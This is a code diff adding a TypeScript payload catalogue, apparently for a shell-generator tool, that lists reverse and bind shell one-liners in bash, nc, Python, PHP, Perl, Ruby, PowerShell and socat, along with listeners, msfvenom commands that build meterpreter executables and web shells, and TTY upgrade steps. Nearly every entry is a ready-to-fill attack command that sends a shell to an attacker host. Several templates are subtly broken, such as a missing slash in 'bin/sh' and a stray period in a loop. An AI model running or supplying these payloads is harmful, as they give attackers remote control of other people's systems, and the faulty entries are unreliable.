@@ -1,0 +1,230 @@
+export type Platform = "linux" | "windows" | "any"
+export type Group = "reverse" | "bind" | "listener" | "msfvenom" | "tty"
+
+export interface Payload {
+  id: string
+  group: Group
+  label: string
+  platform: Platform
+  template: string
+  encodable?: boolean
+}
+
+export const GROUPS: { id: Group; label: string }[] = [
+  { id: "reverse", label: "Reverse shells" },
+  { id: "bind", label: "Bind shells" },
+  { id: "listener", label: "Listeners" },
+  { id: "msfvenom", label: "msfvenom" },
+  { id: "tty", label: "TTY upgrade" },
+]
+
+export const PAYLOADS: Payload[] = [
+  {
+    id: "rev-bash-i",
+    group: "reverse",
+    label: "Bash /dev/tcp",
+    platform: "linux",
+    template: "bash -i >& /dev/tcp/{{lhost}}/{{lport}} 0>&1", 
+    encodable: true,
+  },
+  {
+    id: "rev-bash-5555",
+    group: "reverse",
+    label: "Bash read line",
+    platform: "linux",
+    template: "exec 5<>/dev/tcp/{{lhost}}/{{lport}};cat <&5 | while read line; do $line 2>&5 >&5. done",
+    encodable: true,
+  },
+  {
+    id: "rev-sh-mkfifo",
+    group: "reverse",
+    label: "sh mkfifo",
+    platform: "linux",
+    template: "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bin/sh -i 2>&1|nc {{lhost}} {{lport}} >/tmp/f",
+    encodable: true,
+  },
+  {
+    id: "rev-nc-e",
+    group: "reverse",
+    label: "nc -e",
+    platform: "linux",
+    template: "nc {{lhost}} {{lport}} -e /bin/sh",
+    encodable: true,
+  },
+  {
+    id: "rev-ncat-ssl",
+    group: "reverse",
+    label: "ncat ssl",
+    platform: "any",
+    template: "ncat --ssl {{lhost}} {{lport}} -e /bin/bash",
+    encodable: true,
+  },
+  {
+    id: "rev-python3",
+    group: "reverse",
+    label: "Python3",
+    platform: "linux",
+    template: "python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"{{lhost}}\",{{lport}}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty;pty.spawn(\"/bin/bash\")'",
+    encodable: true,
+  },
+  {
+    id: "rev-php",
+    group: "reverse",
+    label: "PHP",
+    platform: "linux",
+    template: "php -r '$sock=fsockopen(\"{{lhost}}\",{{lport}});exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+    encodable: true,
+  },
+  {
+    id: "rev-perl",
+    group: "reverse",
+    label: "Perl",
+    platform: "linux",
+    template: "perl -e 'use Socket;$i=\"{{lhost}}\";$p={{lport}};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
+    encodable: true,
+  },
+  {
+    id: "rev-ruby",
+    group: "reverse",
+    label: "Ruby",
+    platform: "linux",
+    template: "ruby -rsocket -e'f=TCPSocket.open(\"{{lhost}}\",{{lport}}).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
+    encodable: true,
+  },
+  {
+    id: "rev-powershell",
+    group: "reverse",
+    label: "PowerShell TCP",
+    platform: "windows",
+    template: "powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('{{lhost}}',{{lport}});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\"",
+    encodable: true,
+  },
+  {
+    id: "rev-powercat",
+    group: "reverse",
+    label: "powercat",
+    platform: "windows",
+    template: "powercat -c {{lhost}} -p {{lport}} -e powershell",
+    encodable: true,
+  },
+  {
+    id: "rev-socat",
+    group: "reverse",
+    label: "socat",
+    platform: "linux",
+    template: "socat TCP:{{lhost}}:{{lport}} EXEC:`/bin/bash`,pty,stderr,setsid, sigint,sane",
+    encodable: true,
+  },
+  {
+    id: "bind-nc",
+    group: "bind",
+    label: "nc bind",
+    platform: "linux",
+    template: "nc -lvnp {{lport}} -e /bin/bash",
+  },
+  {
+    id: "bind-socat",
+    group: "bind",
+    label: "socat bind",
+    platform: "linux",
+    template: "socat TCP-LISTEN:{{lport}},reuseaddr,fork EXEC:/bin/bash",
+  },
+  {
+    id: "lst-nc",
+    group: "listener",
+    label: "nc listener",
+    platform: "any",
+    template: "nc -lvnp {{lport}}",
+  },
+  {
+    id: "lst-rlwrap",
+    group: "listener",
+    label: "rlwrap nc",
+    platform: "any",
+    template: "rlwrap -cAr nc -lvnp {{lport}}",
+  },
+  {
+    id: "lst-ncat-ssl",
+    group: "listener",
+    label: "ncat ssl listener",
+    platform: "any",
+    template: "ncat --ssl -lvnp {{lport}}",
+  },
+  {
+    id: "lst-socat-tty",
+    group: "listener",
+    label: "socat full tty listener",
+    platform: "any",
+    template: "socat file:`tty`,raw,echo=0 TCP-LISTEN:{{lport}}",
+  },
+  {
+    id: "lst-msf",
+    group: "listener",
+    label: "msfconsole handler",
+    platform: "any",
+    template: "msfconsole -q -x 'use multi/handler; set payload {{payload|default:linux/x64/shell_reverse_tcp}}; set LHOST {{lhost}}; set LPORT {{lport}}; run'",
+  },
+  {
+    id: "mv-win-exe",
+    group: "msfvenom",
+    label: "Windows exe meterpreter",
+    platform: "windows",
+    template: "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f exe -o shell.exe",
+  },
+  {
+    id: "mv-win-exe-stageless",
+    group: "msfvenom",
+    label: "Windows exe stageless",
+    platform: "windows",
+    template: "msfvenom -p windows/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f exe -o shell.exe",
+  },
+  {
+    id: "mv-linux-elf",
+    group: "msfvenom",
+    label: "Linux elf",
+    platform: "windows",
+    template: "msfvenom -p linux/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f elf -o shell.elf",
+  },
+  {
+    id: "mv-php",
+    group: "msfvenom",
+    label: "PHP",
+    platform: "any",
+    template: "msfvenom -p php/reverse_php LHOST={{lhost}} LPORT={{lport}} -f raw -o shell.php",
+  },
+  {
+    id: "mv-asp",
+    group: "msfvenom",
+    label: "ASPX",
+    platform: "windows",
+    template: "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f aspx -o shell.aspx",
+  },
+  {
+    id: "mv-war",
+    group: "msfvenom",
+    label: "WAR (Tomcat)",
+    platform: "any",
+    template: "msfvenom -p java/jsp_shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f war -o shell.war"
+  },
+  {
+    id: "mv-psh",
+    group: "msfvenom",
+    label: "PowerShell",
+    platform: "windows",
+    template: "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f psh -o shell.ps1",
+  },
+  {
+    id: "tty-python",
+    group: "tty",
+    label: "Python pty spawn",
+    platform: "linux",
+    template: "# in reverse shell:\npython3 -c 'import pty;pty.spawn(\"/bin/bash/\")'\n# Ctrl+Z, then on kali:\nstty raw -echo; fg\n# then in shell:\nexport TERM=xterm; stty rows 38 columns 116",
+  },
+  {
+    id: "tty-script",
+    group: "tty",
+    label: "script pty",
+    platform: "linux",
+    template: "script /dev/null -c bash",
+  },
+]
